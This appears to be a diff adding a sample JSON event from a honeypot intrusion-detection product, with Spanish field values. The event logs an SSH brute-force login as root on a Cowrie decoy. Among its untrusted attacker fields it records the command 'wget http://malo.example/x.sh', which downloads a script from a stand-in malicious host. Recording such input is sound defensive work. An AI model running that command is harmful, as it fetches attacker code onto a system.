@@ -1,0 +1,98 @@
+{
+	"@timestamp": "2026-10-19T10:00:03.000Z",
+	"ecs": {
+		"version": "8.11.0"
+	},
+	"event": {
+		"kind": "event",
+		"action": "autenticacion",
+		"category": [
+			"intrusion_detection"
+		],
+		"severity": 8,
+		"dataset": "sugardaddy.evento",
+		"module": "sugardaddy",
+		"id": "5a1d0000-0000-4000-8000-000000000001"
+	},
+	"source": {
+		"ip": "203.0.113.9",
+		"port": 51234,
+		"user": {
+			"name": "root"
+		}
+	},
+	"host": {
+		"name": "Nodo de Madrid"
+	},
+	"observer": {
+		"vendor": "SeguridadSI",
+		"product": "Sugardaddy",
+		"type": "ids"
+	},
+	"threat": {
+		"framework": "MITRE ATT&CK",
+		"technique": {
+			"id": "T1110",
+			"name": "Brute Force",
+			"reference": "https://attack.mitre.org/techniques/T1110/"
+		}
+	},
+	"message": "Honeypot \"ssh-rrhh\": autenticacion",
+	"tags": [
+		"sugardaddy",
+		"honeypot"
+	],
+	"sugardaddy": {
+		"schema": "sugardaddy.event",
+		"schema_version": "1.1",
+		"kind": "event",
+		"id": "5a1d0000-0000-4000-8000-000000000001",
+		"time": "2026-10-19T10:00:03.000Z",
+		"received_time": "2026-10-19T10:00:04.000Z",
+		"event_type": "authentication",
+		"severity": "high",
+		"sensor_severity": "high",
+		"classification": "suspicious",
+		"confidence": "medium",
+		"alert": null,
+		"decoy": {
+			"id": "ssh-rrhh",
+			"name": "SSH de RRHH",
+			"module": "cowrie",
+			"category": "service"
+		},
+		"sensor": {
+			"id": "sensor-oficina",
+			"name": "Sensor de la oficina"
+		},
+		"node": {
+			"id": "nodo-madrid",
+			"name": "Nodo de Madrid"
+		},
+		"source": {
+			"ip": "203.0.113.9",
+			"port": 51234,
+			"ip_hidden": false
+		},
+		"connection_established": true,
+		"attack": {
+			"technique_id": "T1110",
+			"technique_name": "Brute Force",
+			"url": "https://attack.mitre.org/techniques/T1110/"
+		},
+		"ai_agent": null,
+		"untrusted": {
+			"username": "root",
+			"hostname": null,
+			"details": {
+				"password": "Primavera2026",
+				"comando": "wget http://malo.example/x.sh"
+			}
+		},
+		"producer": {
+			"vendor": "SeguridadSI",
+			"product": "Sugardaddy",
+			"version": "0.33.0"
+		}
+	}
+}
